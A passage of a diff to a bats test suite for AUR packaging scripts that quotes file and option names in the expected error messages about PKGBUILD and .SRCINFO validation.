   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes lines outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes lines outside 'pkgver', 'pkgrel' and checksums"* ]]
 }
 
 # Under a UTF-8 locale . in a regex takes no byte that is no UTF-8, so the comment would stay in pkgver
@@ -8199,7 +8199,7 @@ write_srcinfo_arch() {
   write_srcinfo "$TEST_TMPDIR/prepared/.SRCINFO" 1.1.0 1 "$H3" "$H4"
   LC_ALL=C.UTF-8 run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD adds comments or empty lines to the checksum arrays:"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' adds comments or empty lines to the checksum arrays:"* ]]
 }
 
 @test "pkgbuild_arch_words: refuses a second arch line with a byte that is no UTF-8" {
@@ -8264,7 +8264,7 @@ write_asset_srcinfo() {
   write_asset_pkgbuild "$NEW" 2.5.0rc1 "$V250" 1 "$H2"
   run check_prepared_pkgbuild "$OLD" "$NEW" 2.5.0rc1 1 _deb "${V250%-1}-2"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has _deb=${V250}, expected ${V250%-1}-2"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has _deb=${V250}, expected ${V250%-1}-2"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a PKGBUILD without the asset line" {
@@ -8272,7 +8272,7 @@ write_asset_srcinfo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0 1 _deb "$V250"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD needs one _deb= line, it has 0"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' needs one _deb= line, it has 0"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a second asset line" {
@@ -8282,7 +8282,7 @@ write_asset_srcinfo() {
   sed -i "/^_deb=/a _deb=$V250" "$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 2.5.0rc1 1 _deb "$V250"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD needs one _deb= line, it has 2"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' needs one _deb= line, it has 2"* ]]
 }
 
 @test "check_prepared_pkgbuild: counts only a line that starts with the asset_var" {
@@ -8305,7 +8305,7 @@ write_asset_srcinfo() {
   write_asset_pkgbuild "$NEW" 2.4.6 "$V246_3" 1 "$H2"
   run check_prepared_pkgbuild "$OLD" "$NEW" 2.4.6 2 _deb "$V246_3"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has pkgrel=1, expected 2"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has pkgrel=1, expected 2"* ]]
 }
 
 @test "check_prepared_srcinfo: accepts a source with the new asset value" {
@@ -8368,7 +8368,7 @@ write_asset_srcinfo() {
   write_asset_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.4.6 1 "$V246_3" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.4.6 "" "" 2 "$V246_2" "$V246_3"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO has pkgrel = 1, expected 2"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' has pkgrel = 1, expected 2"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a new asset value that reaches no source" {
@@ -8376,7 +8376,7 @@ write_asset_srcinfo() {
   write_srcinfo "$TEST_TMPDIR/new.SRCINFO" 1.0.0 2 "$H1" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.0.0 "" "" 2 "$V246_2" "$V246_3"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum, so the new asset value reaches no source"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum, so the new asset value reaches no source"* ]]
 }
 
 @test "check_prepared_srcinfo: accepts the AUR copy with its asset value" {
@@ -8413,14 +8413,14 @@ write_asset_dirs() {
   write_asset_dirs 2.4.6 "$V246_2" 1 2.4.6 "$V246_3" 1
   run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 2.4.6 drop "" _deb "$V246_3"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has pkgrel=1, expected 2"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has pkgrel=1, expected 2"* ]]
 }
 
 @test "check_prepared_files: rejects a rebuild two pkgrel ahead" {
   write_asset_dirs 2.4.6 "$V246_2" 1 2.4.6 "$V246_3" 3
   run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 2.4.6 drop "" _deb "$V246_3"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has pkgrel=3, expected 2"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has pkgrel=3, expected 2"* ]]
 }
 
 @test "check_prepared_files: keeps the AUR pkgrel when the AUR has the asset value" {
@@ -8443,7 +8443,7 @@ write_asset_dirs() {
   write_asset_dirs 2.4.6 "$V246_3" 2 2.5.0rc1 "$V250" 3
   run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 2.5.0rc1 drop "" _deb "$V250"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has pkgrel=3, expected 1"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has pkgrel=3, expected 1"* ]]
 }
 
 @test "check_prepared_files: refuses an AUR PKGBUILD without the asset line" {
@@ -8451,7 +8451,7 @@ write_asset_dirs() {
   sed -i '/^_deb=/d' "$TEST_TMPDIR/aur/PKGBUILD"
   run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 2.5.0rc1 drop "" _deb "$V250"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD needs one _deb= line, it has 0"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' needs one '_deb=' line, it has 0"* ]]
 }
 
 @test "check_prepared_files: refuses a quoted asset value in the AUR PKGBUILD" {
@@ -8466,7 +8466,7 @@ write_asset_dirs() {
   write_asset_dirs 2.4.6 "$V246_2" 1.1 2.4.6 "$V246_3" 2
   run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 2.4.6 drop "" _deb "$V246_3"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Rebuilds need an integer pkgrel in the AUR PKGBUILD, it has 1.1"* ]]
+  [[ "$output" == *"Rebuilds need an integer 'pkgrel' in the AUR 'PKGBUILD', it has 1.1"* ]]
 }
 
 # Helper: the AUR at <old pkgver>, <old _deb> and <old pkgrel> of the package of write_asset_pkgbuild,
@@ -8550,7 +8550,7 @@ pkgver_dash: ''"
   setup_asset_package 2.4.6 "$V246_3" 1 2.5.0rc1 "$V250" 1
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 2.5.0rc1
   [ "$status" -eq 1 ]
-  [[ "$output" == *"upstream.asset_var is set, so --asset is needed"* ]]
+  [[ "$output" == *"'upstream.asset_var' is set, so '--asset' is needed"* ]]
 }
 
 @test "update-pkg: --asset needs upstream.asset_var" {
@@ -8558,7 +8558,7 @@ pkgver_dash: ''"
   project: owner/repo"
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --asset "$V250"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--asset needs upstream.asset_var"* ]]
+  [[ "$output" == *"'--asset' needs 'upstream.asset_var'"* ]]
 }
 
 @test "update-pkg: --asset needs a value" {
@@ -8566,7 +8566,7 @@ pkgver_dash: ''"
   project: owner/repo"
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --asset
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--asset needs a value"* ]]
+  [[ "$output" == *"'--asset' needs a value"* ]]
 }
 
 # bash expands a tilde at the start of an assignment: _deb=~root gives the
@@ -8588,7 +8588,7 @@ pkgver_dash: ''"
   asset_var: '$var'"
     run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --asset "$V250"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"upstream.asset_var must be a name that starts with _: '$var'"* ]]
+    [[ "$output" == *"'upstream.asset_var' must be a name that starts with _: '$var'"* ]]
   done
 }
 
@@ -8605,7 +8605,7 @@ pkgver_dash: ''"
   "$TEST_TMPDIR/scripts/update-pkg.sh" demo 2.5.0rc1 --asset "$V250" --prepare "$TEST_TMPDIR/out"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 2.5.0rc1 "$TEST_TMPDIR/out/demo" --asset "${V250%-1}-2"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has _deb=${V250}, expected ${V250%-1}-2"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has _deb=${V250}, expected ${V250%-1}-2"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -8637,14 +8637,14 @@ pkgver_dash: ''"
   "$TEST_TMPDIR/scripts/update-pkg.sh" demo 2.5.0rc1 --asset "$V250" --prepare "$TEST_TMPDIR/out"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 2.5.0rc1 "$TEST_TMPDIR/out/demo"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"upstream.asset_var is set, so --asset is needed"* ]]
+  [[ "$output" == *"'upstream.asset_var' is set, so '--asset' is needed"* ]]
 }
 
 @test "publish-pkg: --asset needs a value" {
   setup_publish
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 1.1.0 "$PREPARED" --asset
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--asset needs a value"* ]]
+  [[ "$output" == *"'--asset' needs a value"* ]]
 }
 
 @test "publish-pkg: refuses an unknown option" {
@@ -9011,7 +9011,7 @@ current: '1.0.0'"
   mock_downloads
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 2.5.0rc1 "$TEST_TMPDIR/out/demo" --asset "$V250"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes lines outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes lines outside 'pkgver', 'pkgrel' and checksums"* ]]
   [ ! -e "$TEST_TMPDIR/curl.args" ]
 }
 
@@ -9030,5 +9030,5 @@ current: '1.0.0'"
   mock_downloads
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 2.5.0rc1 "$TEST_TMPDIR/out/demo"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"upstream.asset_var is set, so --asset is needed"* ]]
+  [[ "$output" == *"'upstream.asset_var' is set, so '--asset' is needed"* ]]
 }
